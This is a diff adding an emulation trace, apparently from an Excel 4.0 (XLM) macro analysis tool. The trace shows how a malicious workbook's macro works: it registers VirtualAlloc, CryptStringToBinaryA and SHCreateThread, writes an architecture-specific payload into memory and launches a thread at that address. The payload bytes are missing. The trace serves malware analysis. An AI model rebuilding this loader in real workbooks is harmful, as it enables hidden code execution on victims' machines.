@@ -1,0 +1,38 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Macro1!A1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Macro1!A1
+DOC:document                                     , RuntimeWarning    , XLM warning: anomaly: stopping WHILE loop at 'Macro1'!A17 because condition references missing cell 'Macro1'!C1
+XLM:A1                                           , FullEvaluation    , GOTO(Macro1!A31)
+XLM:A31                                          , FullEvaluation    , A27()
+XLM:A27                                          , FullEvaluation    , SET.NAME(registerimports,A2)
+XLM:A28                                          , FullEvaluation    , SET.NAME(allocatememory,A6)
+XLM:A29                                          , FullEvaluation    , SET.NAME(writeloop,A13)
+XLM:A30                                          , FullEvaluation    , RETURN()
+XLM:A32                                          , FullEvaluation    , RegisterImports()
+XLM:A2                                           , HostAction        , REGISTER("kernel32","VirtualAlloc","JJJJJ","valloc",,1,9)
+XLM:A3                                           , HostAction        , REGISTER("crypt32","CryptStringToBinaryA","JCJJJNCC","cryptString",,1,9)
+XLM:A4                                           , HostAction        , REGISTER("shlwapi","SHCreateThread","JJCJJ","shCreateThread",,1,9)
+XLM:A5                                           , FullEvaluation    , RETURN()
+XLM:A33                                          , FullEvaluation    , AllocateMemory()
+XLM:A33                                          , FullEvaluation    , SET.NAME(targetaddress,AllocateMemory())
+XLM:A6                                           , FullEvaluation    , SET.NAME(curaddr,1342439424)
+XLM:A7                                           , FullEvaluation    , SET.NAME(targetaddr,0)
+XLM:A8                                           , FullEvaluation    , WHILE(targetAddr=0) -> [true]
+XLM:A9                                           , FullEvaluation    , 	SET.NAME(targetaddr,1342439424)
+XLM:A10                                          , FullEvaluation    , 	SET.NAME(curaddr,1342701568)
+XLM:A11                                          , FullEvaluation    , NEXT
+XLM:A8                                           , FullEvaluation    , WHILE(targetAddr=0) -> [false]
+XLM:A12                                          , FullEvaluation    , 1342439424
+XLM:A34                                          , Branching         , IF(ISNUMBER(SEARCH("32",GET.WORKSPACE(1))),SET.NAME("payload",B1),SET.NAME("payload",C1))
+XLM:A34                                          , FullEvaluation    , [FALSE] SET.NAME(payload,C1)
+XLM:A35                                          , FullEvaluation    , WriteLoop(targetAddress,payload,"")
+XLM:A35                                          , FullEvaluation    , SET.NAME(byteswritten,WriteLoop(targetAddress,payload,""))
+XLM:A13                                          , FullEvaluation    , ARGUMENT(targetwriteaddr,1342439424)
+XLM:A14                                          , FullEvaluation    , ARGUMENT(curwriteref,C1)
+XLM:A15                                          , FullEvaluation    , ARGUMENT(decryptkey,)
+XLM:A16                                          , FullEvaluation    , SET.NAME(curloopwriteaddr,1342439424)
+XLM:A17                                          , FullEvaluation    , WHILE(curWriteRef<>"END") -> [true] [missing C1]
+XLM:A26                                          , FullEvaluation    , 0
+XLM:A36                                          , HostAction        , CALL("Xlcall32","Excel4","2JRJRRRRRRR#",150,,7,"shlwapi","SHCreateThread","JJCJJ",1342439424,"",0,0)
+WINRT                                            , CallDLL           , xlcall32.Excel4(150,,7,"shlwapi","SHCreateThread","JJCJJ",1342439424,"",0,0) -> 0 [PartialEvaluation]
+XLM:A37                                          , End               , HALT()
